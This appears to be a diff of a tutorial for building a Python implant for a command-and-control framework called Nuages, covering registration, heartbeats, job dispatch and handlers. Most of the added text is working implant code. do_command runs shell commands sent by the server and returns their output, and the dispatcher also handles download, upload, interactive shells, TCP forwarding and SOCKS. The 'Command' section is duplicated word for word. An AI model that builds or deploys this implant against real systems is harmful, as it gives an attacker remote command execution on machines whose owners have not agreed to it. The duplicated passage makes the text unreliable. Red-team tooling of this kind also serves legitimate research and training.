@@ -118,7 +118,7 @@ implant.register()
 ```
 When we run the code, we can see in the client that the implant is successfully registered:
 
-![REGISTERED](https://user-images.githubusercontent.com/19682240/80867944-2d6e2480-8c65-11ea-89fb-60ef1e17c91d.png)
+![REGISTERED](https://user-images.githubusercontent.com/19682240/80868645-08c87b80-8c6a-11ea-857c-d8a267e3282a.png)
 
 ### Heartbeats
 Now that our implant is registered, we can implement the main method of our implant. The start method will get it started and the heartbeat method will be called periodically. The **heartbeat **API call is used to send jobs to the Implant: the Implant sends its ID and received a list of jobs from the server.
@@ -146,7 +146,7 @@ implant = NuagesImplant(nuages, config)
 implant.start()
 ```
 
-### Job result
+### Job results
 The last API call we need to implement before being able to execute jobs is **jobresult**. This API call is used by the Implant to return the result of a job to the Server. If the result is too long, it can be chunked into pieces.
 
 ```python
@@ -185,4 +185,100 @@ def jobResult(self, job_id, result, error):
 ```
 Now that we have our basic API calls implemented we can start implementing our first jobs!
 
+## Implementing Jobs
+Job payloads are in the format {Type: "", Options: {}} and can be implemented in anyway desired, although using standardized payloads enables more compatibility for modules and clients down the road. This a list of standard payloads can be found [here](https://github.com/p3nt4/Nuages/wiki/Job-Payloads)
 
+We can add logic to the start function to execute the payloads based on the types. Additionally, we had a generic exception handler to return errors to the server in case of failure. The jobs are executed in separate threads to enable multi tasking.
+
+```python
+def executeJob(self, job):
+    try:
+        if (job["payload"]["type"] == "command"):
+            self.do_command(job)
+        elif (job["payload"]["type"] == "cd"):
+            self.do_cd(job)
+        elif (job["payload"]["type"] == "exit"):
+            self.do_exit(job)
+        elif (job["payload"]["type"] == "configure"):
+            self.do_configure(job)
+        elif (job["payload"]["type"] == "download"):
+            self.do_download(job)
+        elif (job["payload"]["type"] == "upload"):
+            self.do_upload(job)
+        elif (job["payload"]["type"] == "interactive"):
+            self.do_interactive(job)
+        elif (job["payload"]["type"] == "tcp_fwd"):
+            self.do_tcp_fwd(job)
+        elif (job["payload"]["type"] == "socks"):
+            self.do_socks(job)
+    except Exception as e:
+        # If the job fails, we inform the server
+        self.jobResult(job["_id"], str(e), True)
+        raise e
+
+def start(self):
+    # Registering the implant
+    self.register()
+    while True:
+        try:
+            # Obtaining jobs
+            jobs = self.heartbeat()
+            for job in jobs:
+                # Executing each job in a new thread
+                t = Thread(target=self.executeJob, args=([job]))
+                t.daemon = True
+                t.start()
+            time.sleep(int(config["sleep"]))
+        except Exception as e:
+                pass
+```
+
+### Command
+The command payload is the most important as it enables code execution on the implant. It is very simple to implement in Python:
+```python
+def do_command(self, job):
+    # If a path is provided we execute the job in that path
+    if ("path" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["path"])
+    # The command is executed
+    child = subprocess.Popen(job["payload"]["options"]["cmd"], shell = True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+    result = child.communicate()[0]
+    error = (child.returncode != 0)
+    # The result is returned to the server
+    self.jobResult(job["_id"], result.decode("utf-8"), error)
+```
+We can now execute commands on the implant:
+![WHOAMI](https://user-images.githubusercontent.com/19682240/80868646-08c87b80-8c6a-11ea-86f1-1e85b8f27b8f.png)
+
+### Command
+The command payload is the most important as it enables code execution on the implant. It is very simple to implement in Python:
+```python
+def do_command(self, job):
+    # If a path is provided we execute the job in that path
+    if ("path" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["path"])
+    # The command is executed
+    child = subprocess.Popen(job["payload"]["options"]["cmd"], shell = True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+    result = child.communicate()[0]
+    error = (child.returncode != 0)
+    # The result is returned to the server
+    self.jobResult(job["_id"], result.decode("utf-8"), error)
+```
+We can now execute commands on the implant:
+![WHOAMI](https://user-images.githubusercontent.com/19682240/80868646-08c87b80-8c6a-11ea-86f1-1e85b8f27b8f.png)
+
+### CD
+The cd payload is mostly used for convenience.
+```python
+def do_cd(self, job):
+    # The path to execute the CD command from (dir my be a relative path)
+    if ("path" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["path"])
+    # The path to CD into
+    if ("dir" in job["payload"]["options"]):
+        os.chdir(job["payload"]["options"]["dir"])
+    # The new directory is returned to the server
+    self.jobResult(job["_id"], os.getcwd(), False)
+```
+As simple as it is, I think having this payload implemented make our lives a lot easier:
+![CD](https://user-images.githubusercontent.com/19682240/80868770-96a46680-8c6a-11ea-8a32-ecdf4d105929.png)
